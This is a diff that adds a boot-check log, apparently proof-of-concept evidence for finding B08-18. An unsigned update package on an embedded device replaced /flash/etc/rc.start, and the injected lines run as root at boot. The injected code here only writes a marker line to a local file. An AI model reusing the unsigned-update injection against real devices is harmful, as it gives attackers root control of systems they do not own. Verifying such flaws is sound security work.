@@ -1,0 +1,22 @@
+BOOT_3_CHECK
+3
+--- /backup/apps/poc_marker.txt:
+B08-18 PoC: attacker-controlled /flash/etc/rc.start running as uid=0 user=root at Tue Dec 29 00:07:18 UTC 2026
+--- sha256 rc.start installed vs package copy:
+e0a7554864aa24294ff9a47fd316dc971d364bf89b5e2f100ba7c97ff2dceaab  /flash/etc/rc.start
+sha256sum: can't open '/flash/apps/package/rc.start': No such file or directory
+6bc50a310dfb707257b369b6914994610cc1867f402ae4ba9548a13a873bc1db  /flash/apps/package/firmware
+96dd609ee94f3319c58e4bf39bb3ecf6c06a62ef96e52b63872e6869bfd7eef5  /flash/apps/package/upgrade
+sha256sum: can't open '/flash/apps/upgrade/package.tar.gz': No such file or directory
+--- injected lines (head -5 /flash/etc/rc.start):
+#!/bin/sh
+# --- B08-18 PoC: injected by the attacker into the unsigned update package ---
+echo "B08-18 PoC: attacker-controlled /flash/etc/rc.start running as uid=$(id -u) user=$(whoami) at $(date)" >> /backup/apps/poc_marker.txt
+# --- end B08-18 PoC ---
+
+--- processes:
+  732 root     /tmp/app
+tcp        0      0 0.0.0.0:443             0.0.0.0:*               LISTEN      
+tcp        0      0 127.0.0.1:80            0.0.0.0:*               LISTEN      
+CHECK_DONE
+B08MARK1798502870882 rc=0
